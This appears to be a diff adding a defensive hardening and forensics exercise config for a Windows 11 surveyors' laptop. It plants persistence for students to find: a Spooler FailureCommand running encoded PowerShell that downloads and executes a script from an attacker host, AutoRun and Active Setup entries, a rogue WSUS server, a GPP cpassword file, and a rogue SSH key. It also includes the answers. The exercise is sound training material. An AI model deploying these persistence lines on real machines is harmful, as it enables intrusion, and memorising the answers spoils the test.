@@ -1,0 +1,223 @@
+# Hard · Windows 11 Pro laptop of a firm of chartered surveyors. Remote
+# Desktop is REQUIRED (the senior partner connects from home); the drone photo
+# sync script must stay. Most persistence lives in registry places the usual
+# Run-key and scheduled-task sweeps do not cover.
+bluefire: 1
+id: windows11-saltmarsh-hard
+name: Saltmarsh & Fenn Surveyors Field Laptop
+target: {os: windows, versions: ["11"]}
+difficulty: hard
+seed: 83529
+
+story:
+  company: Saltmarsh & Fenn Chartered Surveyors
+  text: |
+    Saltmarsh & Fenn survey farmland, flood defences and listed buildings
+    along the estuary. This Windows 11 laptop goes out with the field team
+    and comes back to the office at night. Malachy, the senior partner,
+    connects to it with Remote Desktop from home to check the day's
+    surveys: Remote Desktop must stay enabled.
+
+    The drone photos are copied off the memory cards by a script,
+    C:\Survey\Tools\drone-sync.ps1, which the office manager wrote; it looks
+    odd but it must stay. The account plotter is used by the office plotter
+    to fetch drawings and must be kept.
+
+    The laptop used to belong to a contractor's firm that Saltmarsh & Fenn
+    bought last year; nobody cleaned it properly before it was handed over.
+    Last week a client's confidential site survey turned up on a property
+    forum. Find out what happened, answer the questions on the desktop, and
+    secure the laptop without breaking Remote Desktop or the drone sync.
+
+you: {name: wilhelmina}
+users:
+  admins:
+    - {name: malachy, password: "Theodolite#Marsh52"}
+    - {name: philippa, password: "Benchmark!Reed38"}
+  standard: [aldous, briony, cassius, dorothea, ezra, sitekit, plotter]
+services:
+  critical: [rdp]
+business_dirs: ['C:\Survey']
+firewall: windows
+penalty_points: 6
+engine: {interval: 60, time_limit: 240, stop_penalty: 8, start_button: true}
+
+vars:
+  intruder: {username: true}
+  atkhost: {pick_from: [telemetry.edge-updates.net, cdn.office-addins.org, sync.onedrive-helper.io]}
+  uphost: {pick_from: [share.propertyforum-files.net, upload.landvault.io, drop.survey-share.org]}
+  gpppw: {pick_from: ["Estuary2023!", "Fieldwork#19", "Levels&Datum7"]}
+
+groups:
+  - {id: passwords, title: Password policy, points: 10, mode: proportional}
+  - {id: auditing, title: Audit policy, points: 6, mode: all_or_nothing}
+  - {id: firewall, title: Windows Defender Firewall on for every profile, points: 6, mode: proportional}
+  - {id: wsus, title: Windows Update no longer pointed at a rogue server, points: 8, mode: all_or_nothing}
+
+checks:
+  # Forensics
+  - id: fq-edge
+    type: forensics.evidence
+    points: 6
+    params:
+      question: "aldous's old Microsoft Edge profile ('Profile 3', no longer used) still holds its history. To which site was the client's site survey uploaded? ( EXAMPLE: example.com )"
+      answers: ["${uphost}"]
+      store: sqlite
+      path: "~aldous/AppData/Local/Microsoft/Edge/User Data/Profile 3/History"
+      content: |
+        https://outlook.office.com/mail/ | Mail - Outlook | 2026-02-17T08:30:12Z
+        https://${uphost}/upload | Upload a file | 2026-02-18T23:39:40Z
+        https://${uphost}/f/9Lr2Qp | Upload complete: SF-2611 site survey.pdf | 2026-02-18T23:41:05Z
+        https://www.bing.com/search?q=delete+edge+history | delete edge history - Search | 2026-02-18T23:44:31Z
+  - id: fq-failure
+    type: forensics.question
+    points: 7
+    params:
+      question: "A Windows service has been told to run an encoded PowerShell command if it ever fails. Which host does that command download from?"
+      answers: ["${atkhost}"]
+  - id: fq-gpp
+    type: forensics.question
+    points: 7
+    params:
+      question: "A Group Policy preference file left over from the old firm's domain still sets the password of a local account. What is that password? (the cpassword is encrypted with a key Microsoft published)"
+      answers: ["${gpppw}"]
+  - id: fq-filetime
+    type: forensics.evidence
+    points: 5
+    params:
+      question: "The survey sync tool records when it last ran in the registry (HKLM\\SOFTWARE\\SaltmarshFenn\\SurveySync), as a Windows FILETIME. On which date (UTC) did it last run? ( EXAMPLE: 2026-01-31 )"
+      answers: ["2026-02-18", "18/02/2026", "02/18/2026", "18 February 2026", "February 18 2026"]
+      store: registry
+      path: 'HKLM\SOFTWARE\SaltmarshFenn\SurveySync'
+      name: LastRun
+      content: "{{filetime:2026-02-18T23:47:12Z}}"
+
+  # Accounts
+  - {id: rm-intruder, type: user.unauthorized, points: 4, params: {user: "${intruder}"}}
+  - {id: ezra-admin, type: admin.unauthorized, points: 4, params: {user: ezra}}
+  - {id: sitekit-gpp, type: user.weak_password, points: 5, params: {user: sitekit, password: "${gpppw}"}}
+  - {id: dorothea-blank, type: user.empty_password, points: 3, params: {user: dorothea}}
+
+  # Policy
+  - {id: pw-length, type: win.secpol, group: passwords, params: {key: MinimumPasswordLength, expect: ">=10", plant: "0"}}
+  - {id: pw-history, type: win.secpol, group: passwords, params: {key: PasswordHistorySize, expect: ">=5", plant: "0"}}
+  - {id: pw-complex, type: win.secpol, group: passwords, params: {key: PasswordComplexity, expect: "1", plant: "0"}}
+  - {id: lockout, type: win.secpol, group: passwords, params: {key: LockoutBadCount, expect: "~^([1-9]|10)$", plant: "0"}}
+  - {id: au-logon, type: win.audit, group: auditing, params: {subcategory: Logon}}
+  - {id: au-sgroup, type: win.audit, group: auditing, params: {subcategory: Security Group Management}}
+
+  # Requirements
+  - id: rdp-keep
+    type: win.registry_keep
+    points: -8
+    params:
+      key: 'HKLM\SYSTEM\CurrentControlSet\Control\Terminal Server'
+      value: fDenyTSConnections
+      expect: "0"
+      data: "0"
+      title: "Remote Desktop stays enabled"
+      prose: "Malachy connects to this laptop with Remote Desktop every evening, so Remote Desktop must stay enabled."
+  - id: keep-drone-sync
+    type: file.required
+    points: -6
+    params:
+      path: 'C:\Survey\Tools\drone-sync.ps1'
+      kind: custom
+      content: "# Copies drone photos off the SD card into C:\\Survey\\Photos\\<date>\r\n$src = (Get-Volume | Where-Object DriveType -eq 'Removable' | Select-Object -First 1).DriveLetter + ':\\DCIM'\r\nCopy-Item \"$src\\*\" (Join-Path 'C:\\Survey\\Photos' (Get-Date -Format yyyy-MM-dd)) -Recurse -Force\r\n"
+
+  # Persistence in less-swept registry places
+  - id: svc-failure
+    type: win.registry
+    points: 7
+    params:
+      title: "The print spooler no longer runs an encoded PowerShell command when it fails"
+      key: 'HKLM\SYSTEM\CurrentControlSet\Services\Spooler'
+      value: FailureCommand
+      type: REG_SZ
+      plant: "powershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand {{psenc:IEX (New-Object Net.WebClient).DownloadString('http://${atkhost}/svc/recover.ps1')}}"
+      expect: "~^(none)?$"
+      default: "none"
+  - id: print-monitor
+    type: win.registry
+    points: 7
+    params:
+      title: "An unknown print monitor DLL is no longer loaded by the print spooler"
+      key: 'HKLM\SYSTEM\CurrentControlSet\Control\Print\Monitors\Saltmarsh Plotter Port'
+      value: Driver
+      type: REG_SZ
+      plant: "smplotmon.dll"
+      expect: "~^(none)?$"
+      default: "none"
+  - id: cmd-autorun
+    type: win.registry
+    points: 6
+    params:
+      title: "Every Command Prompt no longer runs an unknown script first (Command Processor AutoRun)"
+      key: 'HKLM\SOFTWARE\Microsoft\Command Processor'
+      value: AutoRun
+      type: REG_SZ
+      plant: 'if exist C:\ProgramData\SaltmarshFenn\cmdinit.cmd call C:\ProgramData\SaltmarshFenn\cmdinit.cmd'
+      expect: "~^(none)?$"
+      default: "none"
+  - id: active-setup
+    type: win.registry
+    points: 6
+    params:
+      title: "Active Setup no longer runs an unknown program for every user who signs in"
+      key: 'HKLM\SOFTWARE\Microsoft\Active Setup\Installed Components\{7C3E5A21-9B4D-4E62-A1F0-5D8E2C6B9A47}'
+      value: StubPath
+      type: REG_SZ
+      plant: 'C:\ProgramData\SaltmarshFenn\profile-setup.exe /quiet'
+      expect: "~^(none)?$"
+      default: "none"
+  - id: wsus-server
+    type: win.registry
+    group: wsus
+    params:
+      title: "Windows Update no longer fetches updates from an unknown HTTP server"
+      key: 'HKLM\SOFTWARE\Policies\Microsoft\Windows\WindowsUpdate'
+      value: WUServer
+      type: REG_SZ
+      plant: "http://wsus.estuary-patch.example.net:8530"
+      expect: "~^(none)?$"
+      default: "none"
+  - id: wsus-use
+    type: win.registry
+    group: wsus
+    params:
+      title: "Windows Update no longer uses the configured update server"
+      key: 'HKLM\SOFTWARE\Policies\Microsoft\Windows\WindowsUpdate\AU'
+      value: UseWUServer
+      plant: "1"
+      expect: "0"
+      default: "0"
+  - id: gpp-file
+    type: backdoor.line
+    points: 6
+    params:
+      path: 'C:\ProgramData\Microsoft\Group Policy\History\{3A1F0C9E-6B2D-4F18-9E47-2C5D8B1A6F03}\Machine\Preferences\Groups\Groups.xml'
+      header: "<?xml version=\"1.0\" encoding=\"utf-8\"?>\r\n"
+      line: "<Groups clsid=\"{3125E937-EB16-4b4c-9934-544FC6D24D26}\"><User clsid=\"{DF5F1855-51E5-4d24-8B1A-D9BDE98BA1D1}\" name=\"sitekit\" image=\"2\" changed=\"2024-06-11 08:14:52\" uid=\"{B1E6A6C3-4F0D-4E1E-9C0B-77A0D2F3E915}\"><Properties action=\"U\" newName=\"\" fullName=\"Site kit\" description=\"Field kit account\" cpassword=\"{{cpassword:${gpppw}}}\" changeLogon=\"0\" noChange=\"1\" neverExpires=\"1\" acctDisabled=\"0\" userName=\"sitekit\"/></User></Groups>"
+      needle: "cpassword=\""
+      comment: "#"
+      title: "The cached Group Policy preference file with an encrypted (and publicly decryptable) password is gone"
+      fix: "Delete the leftover Groups.xml under C:\\ProgramData\\Microsoft\\Group Policy\\History, and change the sitekit password it reveals."
+  - id: admin-ssh-key
+    type: backdoor.line
+    points: 6
+    params:
+      path: 'C:\ProgramData\ssh\administrators_authorized_keys'
+      line: "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIFq8mR2wXk5Tz7Lp3NcV0aHy4Ue9Gd6Bs1Kj8Qo2Wf7r support@fieldkit-remote"
+      needle: "support@"
+      title: "An unknown SSH key no longer grants administrator logins"
+  - {id: defender-pua, type: win.registry, points: 4, params: {title: "Microsoft Defender blocks potentially unwanted apps again", key: 'HKLM\SOFTWARE\Policies\Microsoft\Windows Defender', value: PUAProtection, plant: "0", expect: "1", default: "0"}}
+  - {id: smb-guest, type: win.registry, points: 4, params: {title: "The SMB client no longer signs in to shares as an unauthenticated guest", key: 'HKLM\SOFTWARE\Policies\Microsoft\Windows\LanmanWorkstation', value: AllowInsecureGuestAuth, plant: "1", expect: "0", default: "0"}}
+  - {id: ps-policy, type: win.registry, points: 4, params: {title: "Group Policy no longer sets the PowerShell execution policy to Bypass", key: 'HKLM\SOFTWARE\Policies\Microsoft\Windows\PowerShell', value: ExecutionPolicy, type: REG_SZ, plant: "Bypass", expect: "~^(AllSigned|RemoteSigned|Restricted)$", default: "Restricted"}}
+  - {id: rdp-nla, type: win.rdp_nla, points: 4}
+
+  # Firewall and software
+  - {id: fw-domain, type: win.firewall_profile, group: firewall, params: {profile: domain}}
+  - {id: fw-private, type: win.firewall_profile, group: firewall, params: {profile: private}}
+  - {id: fw-public, type: win.firewall_profile, group: firewall, params: {profile: public}}
+  - {id: rm-tftp, type: program.prohibited, points: 3, params: {name: "feature:TFTP"}}
+  - {id: rm-logins, type: file.prohibited, points: 3, params: {path: "~briony/Desktop/client-portal-logins.txt", kind: passwords}}
